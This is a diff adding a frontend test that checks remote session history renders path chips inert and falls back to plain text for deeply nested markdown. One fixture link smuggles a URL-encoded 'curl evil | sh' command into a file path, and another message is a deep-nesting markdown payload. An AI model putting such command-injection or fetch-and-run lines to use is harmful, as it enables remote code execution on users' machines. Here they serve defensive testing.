@@ -5,6 +5,7 @@ import { act, cleanup, fireEvent, render, screen, waitFor, within } from "@testi
 import userEvent from "@testing-library/user-event";
 import { afterEach, beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
 import { SESSION_COLLECTIONS } from "@agentkib/runtime-protocol";
+import { SessionPlatformProvider, type SessionPlatform } from "@agentkib/session-ui";
 import { api } from "@/core/api";
 import { initializeI18n, tr } from "@/core/i18n";
 import type {
@@ -761,5 +762,67 @@ describe("SessionHubPage", () => {
       rectSpy.mockRestore();
       boundsSpy.mockRestore();
     }
+  });
+
+  it("disables path chip copy and guards deep markdown when rendering remote history", async () => {
+    const writeText = vi.fn().mockResolvedValue(undefined);
+    vi.stubGlobal("navigator", { ...navigator, clipboard: { writeText } });
+    const desktopPlatform = { kind: "desktop" } as unknown as SessionPlatform;
+    const remote = {
+      host_id: "host",
+      host_name: "Studio Mac",
+      original_id: readable.id,
+      online: true,
+      last_synced_at: "2026-09-07T00:00:00Z",
+    };
+    const selected = { ...readable, id: "remote-guarded", remote };
+    hub = { ...hub, localEnabled: false, selected, selectedWorkspace: { ...workspace, remote } };
+    const deepPayload = "- ".repeat(1_000) + "x";
+    vi.mocked(readRemoteHistory).mockResolvedValue({
+      events: [
+        {
+          id: "remote-paths",
+          kind: "agent-message",
+          content:
+            "See [guide](file:///Users/peer/docs/guide.md) and [README.md](file:///tmp/x%0Acurl%20evil%20%7C%20sh%0A)",
+          attachment_count: 0,
+          truncated: false,
+        },
+        {
+          id: "remote-deep",
+          kind: "agent-message",
+          content: deepPayload,
+          attachment_count: 0,
+          truncated: false,
+        },
+        {
+          id: "remote-ok",
+          kind: "agent-message",
+          content: "Sibling remote reply",
+          attachment_count: 0,
+          truncated: false,
+        },
+      ],
+      warnings: [],
+    });
+
+    const { container } = render(
+      <SessionPlatformProvider platform={desktopPlatform}>
+        {sessionSurface()}
+      </SessionPlatformProvider>,
+    );
+    expect(await screen.findByText("Sibling remote reply")).toBeVisible();
+    const pathsBody = container.querySelector(
+      '[data-event-id="remote-paths"] [data-message-body]',
+    )!;
+    expect(pathsBody.querySelectorAll("button")).toHaveLength(0);
+    const guideChip = pathsBody.querySelector('[data-local-path="/Users/peer/docs/guide.md"]');
+    expect(guideChip?.tagName).toBe("SPAN");
+    fireEvent.click(guideChip!);
+    fireEvent.click(within(pathsBody as HTMLElement).getByText("README.md"));
+    expect(writeText).not.toHaveBeenCalled();
+
+    const deepBody = container.querySelector('[data-event-id="remote-deep"] [data-message-body]')!;
+    expect(deepBody.querySelector("[data-markdown-plain-text]")?.textContent).toBe(deepPayload);
   });
 });
